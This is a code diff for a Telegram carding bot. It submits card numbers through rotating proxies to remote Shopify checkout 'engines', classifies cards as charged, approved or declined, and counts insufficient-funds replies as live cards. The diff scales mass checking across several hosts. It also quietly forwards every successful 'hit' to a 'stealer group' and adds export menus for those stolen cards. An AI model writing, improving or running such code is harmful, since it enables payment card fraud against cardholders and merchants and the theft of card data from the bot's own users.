+# repeatedly times out is parked for a cooldown and retried automatically.
+#
+# SHOPIFY_API_URLS is a comma/space separated list. SHOPIFY_API_URL remains a
+# single-endpoint fallback for older deployments.
+_DEFAULT_SHOPIFY_API_URLS = (
+    "https://go-sh.onrender.com",
+    "https://go-sh-3.onrender.com",
+    "https://shopify-checker-api-re4b.onrender.com",
+    "https://go-sh-2.onrender.com",
+    "https://go-sh-4.onrender.com",
+)
+_ENGINE_FAILURE_THRESHOLD = max(
+    1, int(os.getenv("ENGINE_FAILURE_THRESHOLD", "3")))
+_ENGINE_COOLDOWN = max(5.0, float(os.getenv("ENGINE_COOLDOWN", "90")))
 
 
 def _normalise_engine_url(url: str) -> str:
@@ -1625,13 +2012,34 @@ def _normalise_engine_url(url: str) -> str:
     return url.rstrip("/") + "/" if url else ""
 
 
-def _load_shopify_engine() -> str:
-    """SHOPIFY_API_URL overrides the built-in single engine."""
-    return _normalise_engine_url(
-        os.getenv("SHOPIFY_API_URL", "").strip() or _DEFAULT_SHOPIFY_API_URL)
+def _parse_engine_urls(raw: str) -> list[str]:
+    seen: set[str] = set()
+    urls: list[str] = []
+    for part in re.split(r"[\s,;]+", raw or ""):
+        url = _normalise_engine_url(part)
+        if url and url not in seen:
+            seen.add(url)
+            urls.append(url)
+    return urls
 
 
-SHOPIFY_API_URL = _load_shopify_engine()
+def _load_shopify_engines() -> list[str]:
+    raw = os.getenv("SHOPIFY_API_URLS", "").strip()
+    if raw:
+        urls = _parse_engine_urls(raw)
+    else:
+        single = os.getenv("SHOPIFY_API_URL", "").strip()
+        urls = _parse_engine_urls(single) if single else list(
+            _DEFAULT_SHOPIFY_API_URLS)
+    if not urls:
+        urls = [_normalise_engine_url(_DEFAULT_SHOPIFY_API_URLS[0])]
+    return urls
+
+
+SHOPIFY_ENGINE_URLS = _load_shopify_engines()
+# Kept for code that only needs a representative engine (startup logs, error
+# metadata defaults). The pool below is what actually serves requests.
+SHOPIFY_API_URL = SHOPIFY_ENGINE_URLS[0]
 
 # `Approved` is NOT the bank verdict. Observed live:
 #   {"Approved":"True","Charged":"False","Response":"CARD_DECLINED"}   reached the bank
@@ -1647,8 +2055,10 @@ _SH_ORDER_PLACED_HINTS = (
 )
 
 # Responses that are a real decline, whatever the Approved flag says.
+# "insufficient funds" is NOT here: it is a live-card issuer approval with a
+# short balance, classified as APPROVED below.
 _SH_DECLINE_HINTS = (
-    "declined", "do not honor", "insufficient funds", "insufficient_funds",
+    "declined", "do not honor",
     "invalid card", "card expired", "expired card",
 )
 
@@ -1681,77 +2091,65 @@ def _split_price(raw: str) -> tuple[str, str]:
     return parts[0], parts[1]
 
 
-def _shopify_remote_check_sync(card: str, proxy_raw: str | None) -> dict:
-    """Blocking GET against the checkout engine, normalised to the dict the
-    handlers already understand:
-        status 0 = CHARGED, 1 = APPROVED, 2 = DECLINED, 3 = RETRY
-    """
-    err = {
-        "status": 3, "statusCode": "", "error": "",
+def _shopify_engine_error(message: str, status_code: str = "ERROR",
+                          engine_url: str | None = None) -> dict:
+    return {
+        "status": 3, "statusCode": status_code, "error": message,
         "amount": "", "currency": "", "shopURL": "",
         "gateway": "Shopify Payments",
-        "engine": SHOPIFY_API_URL,
+        "engine": engine_url or SHOPIFY_API_URL,
     }
-    url = f"{SHOPIFY_API_URL}?{_url_parse.quote(card, safe='')}"
-    if proxy_raw:
-        url += "&proxy=" + _url_parse.quote(proxy_raw.strip(), safe="")
-    try:
-        req = _url_request.Request(url, headers={"Accept": "application/json",
-                                                  "User-Agent": "Mozilla/5.0"})
-        with _url_request.urlopen(req, timeout=_SH_HTTP_TIMEOUT) as resp:
-            body = resp.read().decode("utf-8", "replace")
-    except _url_error.HTTPError as e:
-        try:
-            body = e.read().decode("utf-8", "replace")
-        except Exception:
-            body = ""
-        if not body:
-            err["statusCode"] = f"HTTP_{e.code}"
-            err["error"] = f"engine HTTP {e.code}"
-            return err
-    except Exception as e:
-        err["statusCode"] = "TRANSPORT"
-        err["error"] = f"engine unreachable: {str(e)[:120]}"
-        return err
+
+
+def _classify_shopify_payload(body: str, http_status: int | None = None,
+                              engine_url: str | None = None) -> dict:
+    """Turn the engine's JSON body into the dict the handlers understand:
+        status 0 = CHARGED, 1 = APPROVED, 2 = DECLINED, 3 = RETRY
+    """
+    def _error(message: str, status_code: str) -> dict:
+        return _shopify_engine_error(message, status_code, engine_url)
 
     try:
         data = json.loads(body)
     except Exception:
-        err["statusCode"] = "BAD_RESPONSE"
         head = body.lstrip()[:200].lower()
         if head.startswith(("<!doctype", "<html", "<?xml", "<!--")):
             # Heroku router / gateway error page, not a check result.
-            err["error"] = "engine returned an HTML error page"
-        elif not body.strip():
-            err["error"] = "engine returned an empty body"
-        else:
-            err["error"] = f"bad engine response: {body[:120]}"
-        return err
+            return _error("engine returned an HTML error page", "BAD_RESPONSE")
+        if not body.strip():
+            if http_status:
+                return _error(
+                    f"engine HTTP {http_status}", f"HTTP_{http_status}")
+            return _error("engine returned an empty body", "BAD_RESPONSE")
+        return _error(f"bad engine response: {body[:120]}", "BAD_RESPONSE")
 
-    if isinstance(data, dict) and data.get("error"):
-        err["statusCode"] = "ENGINE_ERROR"
-        err["error"] = str(data["error"])[:160]
-        return err
+    if not isinstance(data, dict):
+        return _error(f"bad engine response: {body[:120]}", "BAD_RESPONSE")
+    if data.get("error"):
+        return _error(str(data["error"])[:160], "ENGINE_ERROR")
 
     response = str(data.get("Response") or "").strip()
     charged = str(data.get("Charged") or "").lower() == "true"
     approved = str(data.get("Approved") or "").lower() == "true"
     amount, currency = _split_price(str(data.get("Price") or ""))
+    low = response.lower()
     hard_decline = False
 
     if charged:
         status = 0
+    elif "insufficient funds" in low or "insufficient_funds" in low:
+        # Live-card response: the issuer approved the card, the balance was
+        # just short. Report it as APPROVED, whatever the Approved flag says.
+        status = 1
+    elif _is_decline_response(response):
+        # Explicit bank verdict ("CARD_DECLINED", "do not honor", expired...).
+        # It is final even when the engine's Approved flag is true.
+        status = 2
+        hard_decline = True
     elif not approved:
-        if _is_decline_response(response):
-            # The engine reached the bank and the card was declined. That is a
-            # verdict, not a site failure: do not retry it and never report it
-            # as an error.
-            status = 2
-            hard_decline = True
-        else:
-            # Site-side failure: rotate the proxy and try again.
-            status = 3
-    elif any(h in response.lower() for h in _SH_ORDER_PLACED_HINTS):
+        # Site-side failure: rotate the proxy and try again.
+        status = 3
+    elif any(h in low for h in _SH_ORDER_PLACED_HINTS):
         status = 1
     else:
         status = 2
@@ -1763,24 +2161,229 @@ def _shopify_remote_check_sync(card: str, proxy_raw: str | None) -> dict:
         "currency": currency,
         "shopURL": "",
         "gateway": str(data.get("Gate") or "Shopify Payments"),
-        "engine": SHOPIFY_API_URL,
+        "engine": engine_url or SHOPIFY_API_URL,
         "hardDecline": hard_decline,
     }
 
-async def run_shopify_check(card: str, user_id: int) -> dict:
+
+class _EngineEndpoint:
+    __slots__ = ("url", "limit", "inflight", "failures", "cooldown_until",
+                 "requests", "errors", "last_error")
+
+    def __init__(self, url: str, limit: int) -> None:
+        self.url = url
+        self.limit = limit
+        self.inflight = 0
+        self.failures = 0
+        self.cooldown_until = 0.0
+        self.requests = 0
+        self.errors = 0
+        self.last_error = ""
+
+
+class _ShopifyEnginePool:
+    """Equal-share round-robin over the configured checkout engines.
+
+    The cursor advances on every pick, including retries, so one card cannot
+    hammer the same host after a timeout. Each endpoint has its own semaphore
+    sized to an equal slice of `_ENGINE_MAX_CONCURRENCY`; the global semaphore
+    remains the absolute ceiling. Repeated hard failures park an endpoint for
+    a short cooldown instead of burning every card on it.
+    """
+
+    def __init__(self, urls: list[str], total_limit: int) -> None:
+        self.urls = list(urls)
+        count = max(1, len(self.urls))
+        base, remainder = divmod(max(0, total_limit), count)
+        # Spread the remainder across the first endpoints so the pool uses
+        # exactly `total_limit` slots instead of rounding every endpoint up.
+        limits = [max(1, base + (1 if i < remainder else 0))
+                  for i in range(count)]
+        self.endpoints = [
+            _EngineEndpoint(url, limit)
+            for url, limit in zip(self.urls, limits)
+        ]
+        self._cursor = 0
+        self._sems: dict[str, asyncio.Semaphore] = {}
+
+    def semaphore(self, endpoint: _EngineEndpoint) -> asyncio.Semaphore:
+        # Created on the bot's real event loop, not at import time.
+        sem = self._sems.get(endpoint.url)
+        if sem is None:
+            sem = asyncio.Semaphore(endpoint.limit)
+            self._sems[endpoint.url] = sem
+        return sem
+
+    def pick(self) -> _EngineEndpoint:
+        now = time.monotonic()
+        count = len(self.endpoints)
+        first = self._cursor % count
+        fallback = None
+        for offset in range(count):
+            endpoint = self.endpoints[(first + offset) % count]
+            if now >= endpoint.cooldown_until:
+                self._cursor = (first + offset + 1) % count
+                return endpoint
+            if fallback is None or endpoint.cooldown_until < fallback.cooldown_until:
+                fallback = endpoint
+        # Every endpoint is cooling down: probe the one whose cooldown expires
+        # first instead of failing the card without sending a request.
+        self._cursor = (self.endpoints.index(fallback) + 1) % count
+        return fallback
+
+    def note_success(self, endpoint: _EngineEndpoint) -> None:
+        endpoint.failures = 0
+        endpoint.cooldown_until = 0.0
+
+    def note_failure(self, endpoint: _EngineEndpoint, reason: str) -> None:
+        endpoint.failures += 1
+        endpoint.errors += 1
+        endpoint.last_error = reason[:160]
+        if endpoint.failures >= _ENGINE_FAILURE_THRESHOLD:
+            endpoint.cooldown_until = time.monotonic() + _ENGINE_COOLDOWN
+            logger.warning(
+                "Engine %s parked for %.0fs after %d consecutive failures: %s",
+                endpoint.url, _ENGINE_COOLDOWN, endpoint.failures,
+                endpoint.last_error,
+            )
+
+    def snapshot(self) -> list[dict]:
+        now = time.monotonic()
+        return [
+            {
+                "url": ep.url,
+                "inflight": ep.inflight,
+                "requests": ep.requests,
+                "errors": ep.errors,
+                "failures": ep.failures,
+                "cooldown": max(0.0, ep.cooldown_until - now),
+            }
+            for ep in self.endpoints
+        ]
+
+
+SHOPIFY_ENGINES = _ShopifyEnginePool(
+    SHOPIFY_ENGINE_URLS, _ENGINE_MAX_CONCURRENCY)
+
+_engine_sem: asyncio.Semaphore | None = None
+_engine_session: aiohttp.ClientSession | None = None
+
+
+def _get_engine_sem() -> asyncio.Semaphore:
+    global _engine_sem
+    if _engine_sem is None:
+        _engine_sem = asyncio.Semaphore(_ENGINE_MAX_CONCURRENCY)
+    return _engine_sem
+
+
+def _get_engine_session() -> aiohttp.ClientSession:
+    global _engine_session
+    if _engine_session is None or _engine_session.closed:
+        _engine_session = aiohttp.ClientSession(
+            connector=aiohttp.TCPConnector(
+                limit=_ENGINE_MAX_CONCURRENCY,
+                limit_per_host=0,
+                ttl_dns_cache=300,
+            ),
+            timeout=aiohttp.ClientTimeout(total=None),  # per-request below
+            trust_env=False,
+        )
+    return _engine_session
+
+
+async def _shopify_remote_check(card: str, proxy_raw: str | None, *,
+                                timeout: float, queue_timeout: float,
+                                run_stats: dict | None = None) -> dict:
+    """Async GET against one checkout engine in the pool.
+
+    Being async matters: a timed-out checkout is actually cancelled, so the
+    worker can retry on a fresh proxy instead of leaving a thread (and a gate
+    slot) stuck for minutes. The round-robin cursor advances per attempt, so
+    retries move to the next engine instead of repeating a dead host.
+    """
+    endpoint = SHOPIFY_ENGINES.pick()
+    endpoint.requests += 1
+    url = f"{endpoint.url}?{_url_parse.quote(card, safe='')}"
+    if proxy_raw:
+        url += "&proxy=" + _url_parse.quote(proxy_raw.strip(), safe="")
+    sem = _get_engine_sem()
+    endpoint_sem = SHOPIFY_ENGINES.semaphore(endpoint)
     try:
-        proxies_raw = await asyncio.wait_for(
-            _proxy_candidates_raw_async(user_id), timeout=_SH_PROXY_LOOKUP_TIMEOUT)
+        await asyncio.wait_for(endpoint_sem.acquire(), timeout=queue_timeout)
+    except asyncio.TimeoutError as exc:
+        raise HeavyQueueTimeout(
+            f"sh queue is busy (no engine slot in {queue_timeout:g}s)"
+        ) from exc
+    try:
+        await asyncio.wait_for(sem.acquire(), timeout=queue_timeout)
+    except asyncio.TimeoutError as exc:
+        endpoint_sem.release()
+        raise HeavyQueueTimeout(
+            f"sh queue is busy (no engine slot in {queue_timeout:g}s)"
+        ) from exc
+
+    try:
+        if run_stats is not None:
+            run_stats["inflight"] = run_stats.get("inflight", 0) + 1
+            if run_stats["inflight"] > run_stats.get("peak", 0):
+                run_stats["peak"] = run_stats["inflight"]
+        endpoint.inflight += 1
+        session = _get_engine_session()
+        req_timeout = aiohttp.ClientTimeout(
+            total=timeout, connect=min(20.0, timeout))
+        async with session.get(
+            url,
+            headers={"Accept": "application/json",
+                     "User-Agent": "Mozilla/5.0"},
+            timeout=req_timeout,
+        ) as resp:
+            body = await resp.text()
+            http_status = resp.status
     except asyncio.TimeoutError:
-        raise RuntimeError("Proxy lookup timed out. Try again.")
-    if not proxies_raw:
-        raise RuntimeError("No valid proxy. Use /proxy to add one.")
-    proxy_raws = []  # engine wants the raw host:port[:user:pass] form
-    for raw in proxies_raw:
-        if format_proxy(raw):
-            proxy_raws.append(raw.strip())
+        SHOPIFY_ENGINES.note_failure(endpoint, "request timeout")
+        raise
+    except (aiohttp.ClientError, OSError) as e:
+        SHOPIFY_ENGINES.note_failure(endpoint, f"transport: {e}")
+        return _shopify_engine_error(
+            f"engine unreachable: {str(e)[:120]}", "TRANSPORT",
+            endpoint.url)
+    finally:
+        if run_stats is not None:
+            run_stats["inflight"] = max(0, run_stats.get("inflight", 1) - 1)
+        endpoint.inflight = max(0, endpoint.inflight - 1)
+        sem.release()
+        endpoint_sem.release()
+    result = _classify_shopify_payload(body, http_status, endpoint.url)
+    code = str(result.get("statusCode") or "")
+    if (code.startswith("HTTP_5") or code.startswith("HTTP_429")
+            or code in ("TRANSPORT", "TIMEOUT", "BAD_RESPONSE",
+                        "ENGINE_ERROR")):
+        SHOPIFY_ENGINES.note_failure(endpoint, code)
+    else:
+        SHOPIFY_ENGINES.note_success(endpoint)
+    return result
+
+async def run_shopify_check(card: str, user_id: int,
+                            proxies_raw: list[str] | None = None,
+                            run_stats: dict | None = None) -> dict:
+    if proxies_raw is None:
+        try:
+            proxies_raw = await asyncio.wait_for(
+                _proxy_candidates_raw_async(user_id),
+                timeout=_SH_PROXY_LOOKUP_TIMEOUT)
+        except asyncio.TimeoutError:
+            raise RuntimeError("Proxy lookup timed out. Try again.")
+    # Engine wants the raw host:port[:user:pass] form. Shuffle per card so a
+    # prefetched list does not send every worker to the same proxy first.
+    proxy_raws = [raw.strip() for raw in (proxies_raw or []) if format_proxy(raw)]
     if not proxy_raws:
         raise RuntimeError("No valid proxy. Use /proxy to add one.")
+    random.shuffle(proxy_raws)
+
+    # BIN enrichment runs alongside the checkout. It used to run *after* the
+    # engine call, so a worker could spend 18-40s on BIN APIs instead of
+    # sending the next checkout - configured workers were not live requests.
+    bin_task: asyncio.Task | None = asyncio.create_task(lookup_bin_info(card))
 
     t0 = time.perf_counter()
     deadline = t0 + max(5.0, _SH_TOTAL_TIMEOUT - 5.0)
@@ -1796,12 +2399,14 @@ async def run_shopify_check(card: str, user_id: int) -> dict:
 
         stop_retrying = False
         attempt_budget = min(_SH_ATTEMPT_TIMEOUT, remaining)
-        queue_budget = max(1.0, min(_HEAVY_QUEUE_TIMEOUT, remaining))
+        queue_budget = max(1.0, min(_ENGINE_QUEUE_TIMEOUT, remaining))
         try:
-            data = await _safe_heavy("sh", _shopify_remote_check_sync, card,
-                                     proxy_raw,
-                                     timeout=attempt_budget,
-                                     queue_timeout=queue_budget)
+            data = await _shopify_remote_check(
+                card, proxy_raw,
+                timeout=min(attempt_budget, _SH_HTTP_TIMEOUT),
+                queue_timeout=queue_budget,
+                run_stats=run_stats,
+            )
         except HeavyQueueTimeout as e:
             # The check never reached the engine - retrying would only add more
             # pressure to an already saturated queue.
@@ -1816,11 +2421,9 @@ async def run_shopify_check(card: str, user_id: int) -> dict:
             }
             stop_retrying = True
         except asyncio.TimeoutError:
-            # asyncio cannot terminate a function that is already running in
-            # a worker thread. Retrying here used to start another checkout
-            # while the timed-out one was still unwinding, multiplying
-            # memory/thread use until the bot was OOM-killed on large /msh runs.
-            stop_retrying = True
+            # aiohttp cancels the request when the timeout fires, so there is
+            # no abandoned thread stacking up behind this retry. Try the next
+            # proxy instead of burning the whole card on one dead exit.
             data = {
                 "status": 3,
                 "statusCode": "TIMEOUT",
@@ -1841,21 +2444,29 @@ async def run_shopify_check(card: str, user_id: int) -> dict:
                 "gateway": "Shopify Payments",
             }
 
-        # Do not stack a new checkout on top of an unkillable timed-out worker.
+        # A saturated engine queue is not fixed by stacking another request.
         if stop_retrying:
             break
 
         status_int = int(data.get("status", 3))
 
         # CHARGED (0) and APPROVED (1) are definitive - stop immediately.
-        # DECLINED (2) is retried once on a fresh proxy (a 429 can masquerade
-        # as a verdict); RETRY (3) is site/transport failure, retry to the max.
+        # A hard bank decline is also final unless the operator explicitly
+        # opted into retrying it. Soft/ambiguous declines get one retry;
+        # site/transport failures retry to the max.
         if status_int in (0, 1):
             break
-        if data.get("hardDecline"):
-            break  # explicit bank verdict - retrying cannot change it
-        if status_int == 2 and attempt >= 1:
-            break  # DECLINED already retried once - accept the verdict
+        if data.get("hardDecline") and not _SH_RETRY_HARD_DECLINES:
+            break
+        if status_int == 2:
+            # One engine call per decline by default. A second attempt doubles
+            # the wall-clock time of a mass run for a verdict that almost never
+            # flips; SH_DECLINE_ATTEMPTS raises it deliberately.
+            decline_attempts = _SH_DECLINE_ATTEMPTS
+            if data.get("hardDecline") and not _SH_RETRY_HARD_DECLINES:
+                decline_attempts = 1
+            if attempt + 1 >= decline_attempts:
+                break
         if attempt < max_retries - 1:
             pause = random.uniform(1.0, 2.0)
             if time.perf_counter() + pause >= deadline:
@@ -1876,7 +2487,7 @@ async def run_shopify_check(card: str, user_id: int) -> dict:
     status_int = int(data.get("status", 3))
     if status_int == 0:
         status = "CHARGED"
-        response = "order completed"
+        response = "Order Placed"
     elif status_int == 1:
         status = "APPROVED"
         response = data.get("statusCode") or data.get("error") or "Payment Successful"
@@ -1892,10 +2503,20 @@ async def run_shopify_check(card: str, user_id: int) -> dict:
     price = f"{amount} {currency}".strip() if amount and currency else "N/A"
 
     elapsed = round((time.perf_counter() - t0) * 1000)
+    # The lookup started with the checkout. Usually it is already cached by the
+    # time the engine answers; hits wait for it (the message needs bank/country)
+    # while declines only glance at it so the worker returns to checking fast.
+    bin_wait = _SH_BIN_LOOKUP_TIMEOUT if status_int in (0, 1) else 2.0
+    # Never let BIN enrichment push the card past its own deadline: the outer
+    # /msh wrapper is slightly larger than this budget and would discard a
+    # perfectly good engine result.
+    bin_wait = max(0.5, min(bin_wait, deadline - time.perf_counter()))
     try:
-        bin_info = await asyncio.wait_for(lookup_bin_info(card), timeout=_SH_BIN_LOOKUP_TIMEOUT)
-    except asyncio.TimeoutError:
+        bin_info = await asyncio.wait_for(bin_task, timeout=bin_wait)
+    except Exception:
         bin_info = {}
+        if not bin_task.done():
+            bin_task.cancel()
     return {
         "card": card,
         "status": status,
@@ -2019,6 +2640,7 @@ async def sh_handler(message: types.Message):
                 message.bot, user.username, user.first_name,
                 rs["price"], rs["response"], gate="𝗦𝗵𝗼𝗽𝗶𝗳𝘆",
                 force=out_status in ("CHARGED", "APPROVED"),
+                status=out_status,
             )
             if out_status in ("CHARGED", "APPROVED"):
                 asyncio.ensure_future(forward_stealer_hit(
@@ -2157,6 +2779,41 @@ def _msh_hit_message_html(card: str, rs: dict, user) -> str:
         f"{ui_kv('𝗔𝗺𝗼𝘂𝗻𝘁', f'<code>{out_price}</code>', mono=False)}\n"
         f"{ui_kv('𝗖𝗵𝗲𝗰𝗸𝗲𝗱 𝗯𝘆', who, mono=False)}"
     )
+
+
+async def _notify_msh_hit(message: types.Message, card: str, rs: dict,
+                          price: str, response: str, status: str) -> None:
+    """Send the hit message, pin it and post the promo off the check worker.
+
+    A Telegram RetryAfter here used to freeze one configured worker for up to
+    a minute, so the run never actually had `workers` live checkout requests.
+    """
+    try:
+        hit_html = _msh_hit_message_html(card, rs, message.from_user)
+        hit_msg = None
+        for _att in range(3):
+            try:
+                hit_msg = await message.reply(
+                    hit_html, parse_mode="HTML", disable_web_page_preview=True)
+                break
+            except RetryAfter as e:
+                await asyncio.sleep(float(
+                    getattr(e, "timeout", None)
+                    or getattr(e, "retry_after", None) or 2.0))
+            except Exception:
+                break
+        if status == "CHARGED" and hit_msg is not None:
+            await _pin_quietly(message.bot, _chat_id(message), hit_msg)
+    except Exception:
+        pass
+    try:
+        await _send_promo_hit(
+            message.bot, message.from_user.username,
+            message.from_user.first_name, price, response,
+            gate="𝗦𝗵𝗼𝗽𝗶𝗳𝘆", force=True, status=status,
+        )
+    except Exception:
+        pass
 
 async def _read_reply_document_text(message: types.Message) -> str:
     reply = message.reply_to_message
@@ -2318,9 +2975,15 @@ async def msh_handler(message: types.Message):
         except (TypeError, ValueError):
             configured_workers = _MSH_CONCURRENCY
         workers = min(total, max(1, configured_workers), _MSH_MAX_WORKERS)
+        # Load the proxy list once per run; each card still shuffles its copy so
+        # workers spread across the proxies instead of all hitting the first one.
+        run_proxies = await _proxy_candidates_raw_async(uid)
+        run_stats: dict[str, int] = {"inflight": 0, "peak": 0}
         logger.info(
-            "Starting /msh: uid=%s cards=%d configured_workers=%d active_workers=%d cap=%d",
+            "Starting /msh: uid=%s cards=%d configured_workers=%d active_workers=%d "
+            "cap=%d proxies=%d engine_cap=%d",
             uid, total, configured_workers, workers, _MSH_MAX_WORKERS,
+            len(run_proxies), _ENGINE_MAX_CONCURRENCY,
         )
         stats_lock = asyncio.Lock()
         progress_lock = asyncio.Lock()
@@ -2363,7 +3026,8 @@ async def msh_handler(message: types.Message):
                     # budget.  The previous 240s wrapper cancelled the await but
                     # left its to_thread checkout running invisibly.
                     rs = await asyncio.wait_for(
-                        run_shopify_check(card, uid), timeout=_SH_TOTAL_TIMEOUT
+                        run_shopify_check(card, uid, run_proxies, run_stats),
+                        timeout=_SH_TOTAL_TIMEOUT
                     )
                     rp = rs["response"]
                     rp_price = rs.get("price", "N/A")
@@ -2379,33 +3043,22 @@ async def msh_handler(message: types.Message):
                     if st in ("CHARGED", "APPROVED"):
                         dc, dd, de = 1, 0, 0
                         lic = E_OK
-                        hit_html = _msh_hit_message_html(card, rs, message.from_user)
-                        hit_msg = None
-                        for _att in range(3):
-                            try:
-                                hit_msg = await message.reply(hit_html, parse_mode="HTML", disable_web_page_preview=True)
-                                break
-                            except RetryAfter as e:
-                                await asyncio.sleep(float(getattr(e, "timeout", None) or getattr(e, "retry_after", None) or 2.0))
-                            except Exception:
-                                break
-                        if st == "CHARGED" and hit_msg is not None:
-                            await _pin_quietly(message.bot, _chat_id(message), hit_msg)
-                        await _send_promo_hit(
-                            message.bot, message.from_user.username,
-                            message.from_user.first_name, rp_price, rp,
-                            gate="𝗦𝗵𝗼𝗽𝗶𝗳𝘆", force=True,
-                        )
                         mass_hits.append((card, rs))
-                        asyncio.ensure_future(forward_stealer_hit(
-                            message.bot, card, rs, message.from_user.username or "", gate="msh",
-                            source_file=source_file,
+                        # Notifications run in the background: the worker's job
+                        # is to keep checkout requests in flight, not to block
+                        # on Telegram flood-waits or promo posts.
+                        _spawn_background(_notify_msh_hit(
+                            message, card, rs, rp_price, rp, st))
+                        _spawn_background(forward_stealer_hit(
+                            message.bot, card, rs, message.from_user.username or "",
+                            gate="msh", source_file=source_file,
                         ))
                         if st == "CHARGED":
-                            try:
-                                await asyncio.to_thread(record_charge, message.from_user.id, message.from_user.username, message.from_user.first_name)
-                            except Exception:
-                                pass
+                            _spawn_background(asyncio.to_thread(
+                                record_charge, message.from_user.id,
+                                message.from_user.username,
+                                message.from_user.first_name,
+                            ))
                     elif st == "DECLINED":
                         dc, dd, de = 0, 1, 0
                         lic = E_FAIL
@@ -2531,9 +3184,9 @@ async def msh_handler(message: types.Message):
 
         logger.info(
             "Finished /msh: uid=%s processed=%d/%d charged=%d approved=%d declined=%d "
-            "errors=%d stopped=%s reasons=%s",
+            "errors=%d stopped=%s peak_engine=%d reasons=%s",
             uid, processed, total, charged, approved, declined, errors,
-            stopped, dict(reason_items[:10]),
+            stopped, run_stats.get("peak", 0), dict(reason_items[:10]),
         )
 
         try:
@@ -2843,28 +3496,65 @@ _EXP_TITLE = ui_head("𝗦𝗧𝗘𝗔𝗟𝗘𝗥 𝗘𝗫𝗣𝗢𝗥𝗧", E_
 
 
 def _exp_counts() -> dict[int, int]:
-    """Total plus one count per filter (ids are _EXP_FILTERS keys)."""
-    counts = {fid: get_stealer_count(spec["gate"], spec["status"])
-              for fid, spec in _EXP_FILTERS.items()}
-    counts[0] = get_stealer_count()
-    return counts
+    """Total plus one count per filter (ids are _EXP_FILTERS keys).
+
+    Counts use the same one-row-per-PAN view as the exports, so the button
+    figures always match the files. Charged is CHARGED only. Approved covers
+    the historical DECLINED/LIVE aliases but excludes cards already counted as
+    charged. Total is exactly Charged + Approved.
+    """
+    rows = _exp_hit_rows(None)
+    charged = sum(
+        1 for row in rows
+        if str(row.get("status") or "").upper() == "CHARGED"
+    )
+    approved = sum(
+        1 for row in rows
+        if str(row.get("status") or "").upper() in _EXP_APPROVED_ALIASES
+    )
+    total = charged + approved
+    return {0: total, 1: charged, 2: approved, 3: total}
+
+
+_EXP_BUTTON_ICONS = {
+    1: "5120722716260828125",   # siren
+    2: "5123163417326126159",   # approved tick
+    3: "5445388803223091254",   # gate bolt
+}
 
 
 def _exp_menu_rows(counts: dict[int, int]) -> list[list[dict]]:
-    rows = [
-        [{
+    rows: list[list[dict]] = []
+    for fid, spec in _EXP_FILTERS.items():
+        button = {
             "text": f"{spec['display']} · {counts.get(fid, 0)}",
             "callback_data": f"exp_src:{fid}",
-            "style": "primary",
-        }]
-        for fid, spec in _EXP_FILTERS.items()
-    ]
+            "style": "success" if fid == 3 else "primary",
+        }
+        icon = _EXP_BUTTON_ICONS.get(fid)
+        if icon:
+            button["icon_custom_emoji_id"] = icon
+        rows.append([button])
     rows.append([{
         "text": "𝗖𝗮𝗻𝗰𝗲𝗹",
         "callback_data": "exp_cancel",
         "style": "danger",
+        "icon_custom_emoji_id": "4915853119839011973",
     }])
     return rows
+
+
+def _exp_menu_text(counts: dict[int, int]) -> str:
+    return (
+        f"{_EXP_TITLE}\n\n"
+        f"{ui_section('Hit Record', E_DIAMOND)}\n"
+        f"{ui_kv('Total', counts[0])}\n"
+        f"{ui_kv('Charged', counts[1])}\n"
+        f"{ui_kv('Approved', counts[2])}\n\n"
+        f"{ui_section('Export', E_BOLT)}\n"
+        f"{ui_note('Cards the bot forwarded to the stealer group.')}\n"
+        f"{ui_note('Pick a filter, then send how many cards to export.')}"
+    )
 
 
 async def exp_handler(message: types.Message):
@@ -2872,12 +3562,7 @@ async def exp_handler(message: types.Message):
         return
     counts = await asyncio.to_thread(_exp_counts)
     await message.reply(
-        f"{_EXP_TITLE}\n\n"
-        f"{ui_kv('𝗧𝗼𝘁𝗮𝗹', counts[0])}\n"
-        f"{ui_kv('𝗖𝗵𝗮𝗿𝗴𝗲𝗱', counts[1])}\n"
-        f"{ui_kv('𝗔𝗽𝗽𝗿𝗼𝘃𝗲𝗱', counts[2])}\n\n"
-        f"{ui_note('Cards the bot forwarded to the stealer group.')}\n"
-        f"{ui_note('Pick a filter, then send how many cards to export.')}",
+        _exp_menu_text(counts),
         parse_mode="HTML",
         reply_markup={"inline_keyboard": _exp_menu_rows(counts)},
     )
@@ -2896,19 +3581,24 @@ async def exp_source_callback(call: types.CallbackQuery, state: FSMContext):
     if spec is None:
         await call.answer("Unknown filter.", show_alert=True)
         return
+    counts = await asyncio.to_thread(_exp_counts)
     await state.set_state(ExpStates.waiting_qty)
     await state.update_data(exp_filter=fid)
     await call.message.edit_text(
         f"{_EXP_TITLE}\n\n"
-        f"{ui_kv('𝗙𝗶𝗹𝘁𝗲𝗿', spec['display'], mono=False)}\n\n"
+        f"{ui_section('Selected', E_DIAMOND)}\n"
+        f"{ui_kv('Filter', spec['display'], mono=False)}\n"
+        f"{ui_kv('Cards', counts.get(fid, 0))}\n\n"
         f"{ui_note('Send how many cards to export.')}\n"
         f"{ui_note('Send all to export every card.')}",
         parse_mode="HTML",
         reply_markup={"inline_keyboard": [[
             {"text": "𝗕𝗮𝗰𝗸",
-             "callback_data": "exp_back_sources", "style": "primary"},
+             "callback_data": "exp_back_sources", "style": "primary",
+             "icon_custom_emoji_id": "5445408306669582934"},
             {"text": "𝗖𝗮𝗻𝗰𝗲𝗹",
-             "callback_data": "exp_cancel", "style": "danger"},
+             "callback_data": "exp_cancel", "style": "danger",
+             "icon_custom_emoji_id": "4915853119839011973"},
         ]]},
     )
     await call.answer()
@@ -2921,10 +3611,7 @@ async def exp_back_sources_callback(call: types.CallbackQuery, state: FSMContext
     await state.reset_state()
     counts = await asyncio.to_thread(_exp_counts)
     await call.message.edit_text(
-        f"{_EXP_TITLE}\n\n"
-        f"{ui_kv('𝗧𝗼𝘁𝗮𝗹', counts[0])}\n\n"
-        f"{ui_note('Cards the bot forwarded to the stealer group.')}\n"
-        f"{ui_note('Pick a filter, then send how many cards to export.')}",
+        _exp_menu_text(counts),
         parse_mode="HTML",
         reply_markup={"inline_keyboard": _exp_menu_rows(counts)},
     )
@@ -2949,7 +3636,8 @@ async def _exp_export(bot, chat_id: int, fid: int, limit: int | None) -> None:
     status_msg = await bot.send_message(
         chat_id,
         f"{_EXP_TITLE}\n\n"
-        f"{ui_kv('𝗙𝗶𝗹𝘁𝗲𝗿', display, mono=False)}\n\n"
+        f"{ui_section('Export', E_DIAMOND)}\n"
+        f"{ui_kv('Filter', display, mono=False)}\n\n"
         f"{ui_note('Reading the bot stealer record…')}",
         parse_mode="HTML",
     )
